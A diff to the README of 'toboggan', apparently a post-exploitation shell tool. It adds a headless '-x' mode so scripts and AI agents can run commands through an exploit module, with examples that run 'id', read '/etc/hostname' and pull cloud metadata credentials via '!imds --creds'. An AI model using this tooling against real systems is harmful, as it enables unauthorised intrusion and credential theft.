@@ -165,9 +165,40 @@ toboggan --cmd-wrapper 'curl -s --path-as-is -d "echo Content-Type: text/plain; 
 
 ```shell
 toboggan <module> [options]
+toboggan <module> -x <cmd> [-x <cmd> ...] [--json]
 toboggan --cmd-wrapper '<command_template>'
 toboggan --request <burp_file>
 ```
+
+### Non-interactive Mode
+
+`-x` runs one or more commands headlessly and exits, so scripts and AI agents can drive toboggan programmatically:
+
+```shell
+toboggan ~/exploit.py -x 'id' -x 'cat /etc/hostname'
+```
+
+Add `--json` for machine-readable NDJSON (one object per command):
+
+```shell
+toboggan ~/exploit.py -x 'id' -x '!imds --creds' --json
+```
+
+```json
+{"kind":"command","input":"id","ok":true,"output":"uid=33(www-data)","duration":0.42}
+{"kind":"action","input":"!imds --creds","ok":true,"output":"{...}","duration":1.03}
+```
+
+Actions use the same `!` prefix as the interactive terminal. Named pipe actions are rejected since they require a TTY.
+
+> [!TIP]
+> `--json` implies `--quiet` (no banner, log level set to WARNING). Use `--quiet` alone for raw output without JSON framing. The exit code is `0` when every command succeeds, `1` otherwise.
+
+> [!NOTE]
+> `-x` works alongside `--` module arguments: place `-x` before `--` so toboggan parses it, and module flags after.
+> ```shell
+> toboggan ~/exploit.py -x 'id' -- --target 10.0.0.1
+> ```
 
 ### Quick Start
 
